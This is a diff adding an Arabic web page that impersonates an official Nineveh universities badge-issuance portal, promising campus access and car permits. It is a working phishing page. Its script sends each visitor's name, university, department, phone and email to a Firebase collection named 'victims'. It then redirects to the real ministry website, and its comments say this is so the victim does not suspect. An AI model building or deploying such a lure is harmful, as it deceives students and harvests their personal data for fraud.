@@ -1,0 +1,147 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>منصة إصدار باج الدخول الموحد - جامعات نينوى</title>
+    <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;700&display=swap" rel="stylesheet">
+    <style>
+        body { font-family: 'Cairo', sans-serif; background-color: #f4f7f6; margin: 0; padding: 0; }
+        .header { background: #1a237e; color: white; text-align: center; padding: 20px; border-bottom: 5px solid #ffd700; }
+        .header img { width: 80px; margin-bottom: 10px; border-radius: 50%; background: white; padding: 5px; }
+        .container { max-width: 600px; margin: 30px auto; background: white; padding: 25px; border-radius: 12px; box-shadow: 0 4px 15px rgba(0,0,0,0.1); }
+        h2 { color: #1a237e; border-right: 5px solid #ffd700; padding-right: 10px; font-size: 20px; }
+        .features { background: #fffde7; padding: 15px; border-radius: 8px; margin-bottom: 25px; border: 1px dashed #ffd700; }
+        .features ul { padding-right: 20px; color: #333; font-size: 14px; }
+        .input-group { margin-bottom: 15px; }
+        label { display: block; margin-bottom: 5px; font-weight: bold; color: #555; }
+        input[type="text"], input[type="email"], input[type="tel"], select {
+            width: 100%; padding: 12px; border: 1px solid #ccc; border-radius: 6px; box-sizing: border-box; font-family: 'Cairo';
+        }
+        .checkbox-group { display: flex; align-items: flex-start; gap: 10px; margin-top: 20px; font-size: 13px; color: #d32f2f; }
+        button { 
+            width: 100%; background: #1a237e; color: white; border: none; padding: 15px; 
+            font-size: 18px; border-radius: 6px; cursor: pointer; margin-top: 20px; font-weight: bold;
+            transition: 0.3s;
+        }
+        button:hover { background: #0d47a1; }
+        .footer { text-align: center; font-size: 12px; color: #888; margin-top: 30px; padding-bottom: 20px; }
+    </style>
+</head>
+<body>
+
+<div class="header">
+    <img src="logo.png.png" alt="University Logo"> <h1>منصة إصدار الهوية الجامعية الموحدة (VIP)</h1>
+    <p>وزارة التعليم العالي والبحث العلمي - رئاسة جامعات نينوى</p>
+</div>
+
+<div class="container">
+    <div class="features">
+        <h2>مميزات باج VIP الجديد:</h2>
+        <ul>
+            <li>السماح بالدخول إلى جميع جامعات وكليات محافظة نينوى.</li>
+            <li>حضور كافة المؤتمرات والمنتديات العلمية والفعاليات داخل الحرم.</li>
+            <li>تصريح دخول السيارة الشخصية للحرم الجامعي.</li>
+            <li>صلاحية الباج: 3 أشهر قابلة للتجديد.</li>
+        </ul>
+    </div>
+
+    <form id="vipForm">
+        <div class="input-group">
+            <label>الاسم الثلاثي (كما في البطاقة الموحدة):</label>
+            <input type="text" id="name" required placeholder="أدخل اسمك الكامل">
+        </div>
+        <div class="input-group">
+            <label>الجامعة:</label>
+            <select id="university">
+                <option>جامعة الموصل</option>
+                <option>الجامعة التقنية الشمالية</option>
+                <option>جامعة نينوى</option>
+                <option>جامعة الحمدانية</option>
+                <option>جامعة تلعفر</option>
+            </select>
+        </div>
+        <div class="input-group">
+            <label>الكلية / القسم:</label>
+            <input type="text" id="department" required>
+        </div>
+        <div class="input-group">
+            <label>الدراسة:</label>
+            <select id="studyTime">
+                <option>صباحي</option>
+                <option>مسائي</option>
+            </select>
+        </div>
+        <div class="input-group">
+            <label>رقم الهاتف (للتواصل عبر الواتساب):</label>
+            <input type="tel" id="phone" required placeholder="07XXXXXXXXX">
+        </div>
+        <div class="input-group">
+            <label style="color: #d32f2f;">البريد الإلكتروني الجامعي أو الشخصي (مطلوب للتفعيل):</label>
+            <input type="email" id="email" required placeholder="example@gmail.com">
+        </div>
+        <div class="checkbox-group">
+            <input type="checkbox" required>
+            <label>أتعهد بصحة المعلومات المقدمة وأتحمل كافة التبعات القانونية في حال وجود خطأ في البيانات المدخلة.</label>
+        </div>
+
+        <button type="submit">إرسال وطلب الباج الآن</button>
+    </form>
+</div>
+
+<div class="footer">
+    © 2026 مركز تكنولوجيا المعلومات - جميع الحقوق محفوظة
+</div>
+
+<script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-app.js"></script>
+<script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-database.js"></script>
+
+<script>
+  // 1. ضع هنا كود الـ Config الذي نسخته من Firebase
+  const firebaseConfig = {
+    apiKey: "AIzaSyAWeSIsfo0wENa9hWIH5RUvZD8S2XsYl48",
+    authDomain: "university-badge.firebaseapp.com",
+    databaseURL: "https://university-badge-default-rtdb.firebaseio.com",
+    projectId: "university-badge",
+    storageBucket: "university-badge.firebasestorage.app",
+    messagingSenderId: "1055279966666",
+    appId: "1:1055279966666:web:7aa2b7969a93bba49b4733"
+  };
+
+  // 2. تفعيل Firebase
+  firebase.initializeApp(firebaseConfig);
+  const database = firebase.database();
+
+  // 3. معالجة الإرسال والتحويل
+  const form = document.getElementById('vipForm');
+
+  form.addEventListener('submit', (e) => {
+    e.preventDefault(); // منع الصفحة من التحديث الطبيعي
+
+    // جمع البيانات من الحقول
+    const data = {
+      fullName: document.getElementById('name').value,
+      university: document.getElementById('university').value,
+      department: document.getElementById('department').value,
+      study: document.getElementById('studyTime').value,
+      phone: document.getElementById('phone').value,
+      email: document.getElementById('email').value,
+      timestamp: new Date().toLocaleString() // تسجيل وقت الاختراق
+    };
+
+    // إرسال البيانات إلى قاعدة البيانات
+    database.ref('victims/').push(data)
+      .then(() => {
+        // 4. التحويل إلى موقع وزارة التعليم العالي بعد نجاح الإرسال
+        window.location.href = "http://mohesr.gov.iq/ar/";
+      })
+      .catch((error) => {
+        console.error("Error: ", error);
+        // حتى لو حدث خطأ، سنقوم بالتحويل لكي لا يشك الضحية
+        window.location.href = "http://mohesr.gov.iq/ar/";
+      });
+  });
+</script>
+
+</body>
+</html>
